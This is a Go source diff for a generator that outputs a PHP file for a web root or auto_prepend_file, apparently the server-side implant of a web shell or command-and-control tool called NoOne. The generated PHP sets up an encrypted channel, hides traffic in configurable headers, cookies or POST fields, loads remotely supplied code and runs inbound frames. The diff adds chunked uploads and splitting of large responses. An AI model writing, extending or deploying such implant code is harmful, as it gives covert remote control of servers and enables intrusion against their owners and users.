@@ -71,7 +71,9 @@ func GeneratePHPWithTrafficProfile(pskHex, siteBaseIDHex string, prependMode boo
 		filename = "noone-prepend.php"
 		profile = "prepend"
 	}
-	content := phpTemplateWhitespace(configuration + phpBootstrapTemplate + phpHTTPAdapter(tp) + tail + "});\n")
+	needReqChunk := !traffic.IsBodyCarrier(tp.Request.Carrier.Type)
+	needRespPull := tp.Response.Carrier.Type == traffic.CarrierHeader || tp.Response.Carrier.Type == traffic.CarrierCookie
+	content := compactPHPSource(configuration + phpBootstrapFor(needReqChunk, needRespPull) + phpHTTPAdapter(tp) + tail + "});\n")
 	return &BuildResult{Runtime: "php", Profile: profile, Filename: filename, ContentType: "text/plain; charset=utf-8", Content: content, DeployGuide: "### PHP Deployment Guide\n1. Deploy the generated file to the configured web root or auto_prepend_file path.\n2. Configure the endpoint URL and connection contract in NoOne Control.", RollbackGuide: "### PHP Rollback Guide\n1. Remove the generated file and any auto_prepend_file or require_once registration.", SHA256: SHA256HexString(content)}
 }
 
@@ -95,7 +97,7 @@ func phpTemplateWhitespace(source string) string {
 	return out.String()
 }
 
-const phpBootstrapTemplate = `
+const phpBootstrapBase = `
 $cfg['prk'] = hash_hmac('sha256', $cfg['psk'], $cfg['site'], true);
 foreach (array('magic' => 'magic', 'decrypt' => 'c2e/enc', 'verify' => 'c2e/mac', 'encrypt' => 'e2c/enc', 'sign' => 'e2c/mac') as $k => $l) $cfg[$k] = hash_hmac('sha256', "nnep4/$l\x01", $cfg['prk'], true);
 $cfg['magic'] = substr($cfg['magic'], 0, 2);
@@ -311,6 +313,53 @@ function nnStageInline($cfg, $req, $p, $isBody) {
     if (strlen($in) < 64 || strlen($in) > 1048640) return nnErr($cfg, $req, 'chunk_invalid');
     try { return nnConn($cfg, $src, 'ephemeral')->handleInboundFrame($in, time()); } catch (Throwable $e) { return nnErr($cfg, $req, 'load_failed'); } catch (Exception $e) { return nnErr($cfg, $req, 'load_failed'); }
 }
+//@@NN_RESP_BEGIN
+function nnStashResp($cfg, $outWire) {
+    if (($cfg['caps'] & 3) === 0) return null;
+    $id = nnRand(8);
+    if (!nnWrite($cfg, 'resp_' . bin2hex($id), $outWire, 90)) return null;
+    $slice = substr($outWire, 0, 1800);
+    $req = array('suite' => ord($outWire[4]), 'worker' => substr($outWire, 20, 4), 'trace' => substr($outWire, 36, 12));
+    return nnPack($cfg, 0, 0x20, $req, "NNBS\x04\x04" . $id . pack('NN', strlen($outWire), 0) . $slice);
+}
+function nnPullResp($cfg, $req, $p) {
+    if (($cfg['caps'] & 3) === 0 || strlen($p) !== 18) return nnErr($cfg, $req, 'chunk_invalid');
+    $slot = 'resp_' . bin2hex(substr($p, 6, 8));
+    $off = (int) nnU32($p, 14);
+    $f = false; $data = nnRead($cfg, $slot, $f);
+    if (!$f || !is_string($data) || $off < 0 || $off >= strlen($data)) return nnErr($cfg, $req, 'chunk_invalid');
+    $slice = substr($data, $off, 1800);
+    if ($off + strlen($slice) >= strlen($data)) nnDel($cfg, $slot);
+    return nnPack($cfg, 0, 0x20, $req, "NNBS\x04\x04" . substr($p, 6, 8) . pack('NN', strlen($data), $off) . $slice);
+}
+//@@NN_END
+//@@NN_REQ_BEGIN
+function nnFrameChunk($cfg, $req, $p, $conn) {
+    if (($cfg['caps'] & 3) === 0 || strlen($p) <= 56 || ord($p[6]) !== 0 || ord($p[7]) !== 0) return nnErr($cfg, $req, 'chunk_invalid');
+    $idx = ord($p[16]) * 256 + ord($p[17]); $tot = ord($p[18]) * 256 + ord($p[19]); $decl = (int) nnU32($p, 20);
+    if ($tot < 1 || $tot > 300 || $idx >= $tot || $decl < 64 || $decl > 524288 || ($decl !== strlen($p) - 56 && $tot === 1)) return nnErr($cfg, $req, 'chunk_invalid');
+    $slot = 'ftransfer_' . bin2hex(substr($p, 8, 8));
+    if ($idx === 0 && $cfg['disk'] && $cfg['mem'] === '') {
+        $act = glob(nnPath($cfg, 'ftransfer_*')); $live = 0;
+        if (is_array($act)) foreach ($act as $fp) { if (@filemtime($fp) < time() - 60) @unlink($fp); else $live++; }
+        if ($live >= 8) return nnErr($cfg, $req, 'too_many_transfers');
+    }
+    $f = false;
+    $h = $idx === 0 ? pack('nnN', 0, $tot, $decl) . $p[6] . substr($p, 24, 32) : nnRead($cfg, $slot, $f);
+    if (!is_string($h) || strlen($h) < 41 || ord($h[0]) * 256 + ord($h[1]) !== $idx || ord($h[2]) * 256 + ord($h[3]) !== $tot || (int) nnU32($h, 4) !== $decl || $h[8] !== $p[6] || substr($h, 9, 32) !== substr($p, 24, 32)) { if ($idx === 0) nnDel($cfg, $slot); return nnErr($cfg, $req, 'chunk_invalid'); }
+    $d = ($idx === 0 ? '' : substr($h, 41)) . substr($p, 56);
+    if (strlen($d) > $decl) { nnDel($cfg, $slot); return nnErr($cfg, $req, 'chunk_invalid'); }
+    if ($idx + 1 < $tot) {
+        if (!nnWrite($cfg, $slot, pack('n', $idx + 1) . substr($h, 2, 39) . $d, 90)) return nnErr($cfg, $req, 'storage_failed');
+        return nnPack($cfg, 0, 0x21, $req, "NNBS\x04\x00" . pack('n', $idx + 1));
+    }
+    nnDel($cfg, $slot);
+    if (strlen($d) !== $decl) return nnErr($cfg, $req, 'chunk_invalid');
+    if (!nnEq(hash('sha256', $d, true), substr($h, 9, 32))) return nnErr($cfg, $req, 'digest_mismatch');
+    $out = $conn->handleInboundFrame($d, time());
+    return is_string($out) ? $out : nnErr($cfg, $req, 'exec_failed');
+}
+//@@NN_END
 function nooneBootstrapRequest($cfg, $w, $isBody) {
     static $conn = null, $boot = null;
     if ($conn !== null && (ord($w[3]) & 0x20) === 0) return $conn->handleInboundFrame($w, time());
@@ -327,14 +376,50 @@ function nooneBootstrapRequest($cfg, $w, $isBody) {
     }
     if (!nnAcceptNonce($cfg, $req['nonce'])) return null;
     $p = $req['plain'];
-    if (strlen($p) < 56 || substr($p, 0, 5) !== "NNBS\x04") return nnErr($cfg, $req, 'chunk_invalid');
+    if (strlen($p) < 6 || substr($p, 0, 5) !== "NNBS\x04") return nnErr($cfg, $req, 'chunk_invalid');
     $op = ord($p[5]);
+//@@NN_ANY_BEGIN
+    if (%NN_CHUNK_OP_COND%) {
+        if ($conn === null) {
+            $f = false; $src = nnRead($cfg, 'source', $f);
+            if ($f && is_string($src)) {
+                $m = $cfg['mem'] !== '' ? $cfg['mem'] : ($cfg['resident'] ? 'process_mem' : 'ephemeral');
+                try { $conn = nnConn($cfg, $src, $m); } catch (Throwable $e) { nnDel($cfg, 'source'); $conn = null; } catch (Exception $e) { nnDel($cfg, 'source'); $conn = null; }
+            }
+        }
+        if ($conn === null) {
+            $f = false;
+            if ($boot === null) { $st = nnRead($cfg, 'boot', $f); if ($f && strlen($st) === 8) $boot = $st; else { $boot = nnRand(8); nnWrite($cfg, 'boot', $boot, 0); } }
+            return nnPack($cfg, $req['mode'], 0x31, $req, "NNBS\x04\x04" . chr($cfg['caps']) . "\x00" . pack('NN', 0, 262144) . $boot);
+        }
+        return %NN_CHUNK_OP_RETURN%;
+    }
+//@@NN_END
+    if (strlen($p) < 56) return nnErr($cfg, $req, 'chunk_invalid');
     if ($op === 1) return nnStageChunk($cfg, $req, $p);
     if ($op === 2) return nnStageInline($cfg, $req, $p, $isBody);
     return nnErr($cfg, $req, 'chunk_invalid');
 }
 }
 `
+
+func phpBootstrapFor(needReqChunk, needRespPull bool) string {
+	source := renderBootstrapTemplate(phpBootstrapBase, needReqChunk, needRespPull)
+	if needReqChunk || needRespPull {
+		condition := "$op === 3 || $op === 4"
+		result := "$op === 4 ? nnPullResp($cfg, $req, $p) : nnFrameChunk($cfg, $req, $p, $conn)"
+		if needReqChunk && !needRespPull {
+			condition = "$op === 3"
+			result = "nnFrameChunk($cfg, $req, $p, $conn)"
+		} else if !needReqChunk && needRespPull {
+			condition = "$op === 4"
+			result = "nnPullResp($cfg, $req, $p)"
+		}
+		source = strings.Replace(source, "%NN_CHUNK_OP_COND%", condition, 1)
+		source = strings.Replace(source, "%NN_CHUNK_OP_RETURN%", result, 1)
+	}
+	return source
+}
 
 func phpHTTPAdapter(tp traffic.TrafficProfile) string {
 	var out strings.Builder
@@ -499,17 +584,20 @@ elseif ($gate && isset($_POST[$f]) && is_string($_POST[$f])) $carrier = $_POST[$
         @ini_set('zlib.output_compression', '0');
         while (ob_get_level() > 0 && @ob_end_clean()) {}
 `)
+	phpEncExpr := "$out"
 	switch tp.Response.Encoding {
 	case traffic.EncodingRaw:
-		out.WriteString("$enc = $out;\n")
+		phpEncExpr = "$out"
 	case traffic.EncodingHex:
-		out.WriteString("$enc = bin2hex($out);\n")
+		phpEncExpr = "bin2hex($out)"
 	case traffic.EncodingBase64:
-		out.WriteString("$enc = base64_encode($out);\n")
+		phpEncExpr = "base64_encode($out)"
 	case traffic.EncodingBase64URL:
-		out.WriteString("$enc = rtrim(strtr(base64_encode($out), '+/', '-_'), '=');\n")
+		phpEncExpr = "rtrim(strtr(base64_encode($out), '+/', '-_'), '=')"
 	}
+	fmt.Fprintf(&out, "$enc = %s;\n", phpEncExpr)
 	if tp.Response.Carrier.Type == traffic.CarrierHeader || tp.Response.Carrier.Type == traffic.CarrierCookie {
+		fmt.Fprintf(&out, "if (strlen($enc) > 4096 && (ord($out[3]) & 0x20) === 0 && ($cfg['caps'] & 3) !== 0) { $stashed = nnStashResp($cfg, $out); if (is_string($stashed)) { $out = $stashed; $enc = %s; } }\n", phpEncExpr)
 		out.WriteString("if (strlen($enc) > 4096) { header('HTTP/1.1 500 Internal Server Error', true, 500); exit; }\n")
 	}
 	out.WriteString(`if (function_exists('http_response_code')) http_response_code($cfg['status']);
